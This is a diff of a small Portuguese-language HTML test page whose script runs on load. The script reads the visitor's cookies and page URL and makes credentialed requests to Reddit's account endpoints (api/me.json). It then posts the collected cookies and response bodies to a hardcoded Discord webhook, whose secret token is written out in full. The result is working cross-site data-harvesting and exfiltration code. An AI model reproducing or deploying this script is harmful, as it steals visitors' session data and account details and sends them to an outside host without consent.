@@ -2,34 +2,76 @@
 <html lang="pt-BR">
 <head>
   <meta charset="utf-8">
-  <title>Meu Laboratorio</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Lab 2</title>
 </head>
-<body style="font-family: sans-serif; padding: 20px;">
-  <h1>Pagina de teste</h1>
-  <div id="saida">Carregando...</div>
+<body style="font-family: sans-serif; padding: 20px; line-height: 1.7;">
+  <h1>Teste com Reddit</h1>
+  <div id="saida" style="white-space: pre-wrap;">Rodando...</div>
 
   <script>
-    var webhook = 'https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR';
+    var WEBHOOK = 'https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR';
 
-    document.cookie = 'cookie_exemplo_1=valor_aaa; path=/';
-    document.cookie = 'cookie_exemplo_2=valor_bbb; path=/';
+    var ENDPOINTS = [
+      'https://www.reddit.com/api/me.json',
+      'https://www.reddit.com/api/v1/me.json'
+    ];
 
-    var dados =
-      'Origem: '    + location.origin + '\n' +
-      'Cookies: '   + document.cookie + '\n' +
-      'Navegador: ' + navigator.userAgent;
+    var relatorio = [];
+    var saida = document.getElementById('saida');
 
-    fetch(webhook, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ content: '`' + dados.slice(0, 1900) + '`' })
-    })
-      .then(function () {
-        document.getElementById('saida').innerHTML = 'Mensagem enviada! Olha o Discord.';
+    function anotar(linha) {
+      relatorio.push(linha);
+      saida.textContent = relatorio.join('\n');
+    }
+
+    function formatar(texto) {
+      var limpo = texto.replace(/```/g, "'''");
+      var MAX = 1900;
+      return '```\n' + limpo.slice(0, MAX) + (limpo.length > MAX ? '\n[TRUNCADO]' : '') + '\n```';
+    }
+
+    function enviar() {
+      fetch(WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content: formatar(relatorio.join('\n')) })
       })
-      .catch(function (e) {
-        document.getElementById('saida').innerHTML = 'Erro: ' + e;
-      });
+        .then(function (res) {
+          anotar('');
+          anotar('webhook: HTTP ' + res.status);
+          saida.textContent = relatorio.join('\n');
+        })
+        .catch(function (e) {
+          saida.textContent = relatorio.join('\n') + '\nwebhook falhou: ' + e.message;
+        });
+    }
+
+    anotar('pagina:  ' + location.href);
+    anotar('origem:  ' + location.origin);
+    anotar('cookies: ' + (document.cookie || '(vazio)'));
+    anotar('horario: ' + new Date().toISOString());
+    anotar('');
+
+    var pendentes = ENDPOINTS.length;
+
+    ENDPOINTS.forEach(function (url) {
+      var nome = url.replace('https://www.reddit.com', '');
+
+      fetch(url, { credentials: 'include' })
+        .then(function (res) {
+          return res.text().then(function (corpo) {
+            anotar(nome + ' -> HTTP ' + res.status);
+            anotar('   corpo: ' + (corpo.slice(0, 150) || '(vazio)'));
+          });
+        })
+        .catch(function (e) {
+          anotar(nome + ' -> FALHOU: ' + e.message);
+        })
+        .then(function () {
+          if (--pendentes === 0) enviar();
+        });
+    });
   </script>
 </body>
 </html>
